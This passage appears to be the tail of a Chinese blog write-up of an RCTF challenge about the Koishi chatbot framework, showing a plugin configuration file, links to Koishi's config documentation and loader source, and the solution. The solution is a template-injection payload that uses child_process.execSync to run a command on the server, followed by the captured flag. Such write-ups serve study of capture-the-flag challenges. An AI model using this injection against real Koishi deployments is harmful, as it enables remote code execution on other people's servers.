+theme-vanilla:zw7dvu: {}
+group:storage:
+~database-mongo:e4iopx:
+database: koishi
+~database-mysql:sqfsc4:
+database: koishi
+~database-postgres:yixoph:
+database: koishi
+database-sqlite:l9px0e:
+path: data/koishi.db
+assets-local:9psdxd: {}
+group:adapter:
+~adapter-dingtalk:nt9ml6: {}
+~adapter-discord:cm64td:
+token: null
+~adapter-kook:x2laqr: {}
+~adapter-lark:93xiqh: {}
+~adapter-line:zwdbcy: {}
+~adapter-mail:1yn601: {}
+~adapter-matrix:ptr0p2: {}
+~adapter-qq:zte6li: {}
+~adapter-satori:wqcyyw: {}
+~adapter-slack:sfujrd: {}
+~adapter-telegram:lffgys: {}
+~adapter-wechat-official:k7ypgi: {}
+~adapter-wecom:2lxd3k: {}
+~adapter-whatsapp:k4wpu1: {}
+~adapter-zulip:gdig38: {}
+group:develop:
+$if: env.NODE_ENV     'development'
+hmr:s1k6y8:
+root: .
+```
+
+[https://koishi.chat/zh-CN/guide/develop/config.html#使用环境变量](https://koishi.chat/zh-CN/guide/develop/config.html#%E4%BD%BF%E7%94%A8%E7%8E%AF%E5%A2%83%E5%8F%98%E9%87%8F)
+
+<https://github.com/koishijs/koishi/blob/cbc18a1d1a240ab96704dc04bcb30ad080e25a96/packages/loader/src/shared.ts#L325>
+
+过滤器模版注入,然后外带信息就好了
+
+```
+${{process.mainModule.require('child_process').execSync('/readflag >/koishi/flag') }}
+
+RCTF{You_now_g0t_the_heart_0f_koishi!}
+```
+
+[上一篇
+原型链污染](/%E5%8E%9F%E5%9E%8B%E9%93%BE%E6%B1%A1%E6%9F%93/)
+[下一篇
+N1的2月题](/N1-2%E6%9C%88/)
+
+[按标签浏览全部文章](/tags/)
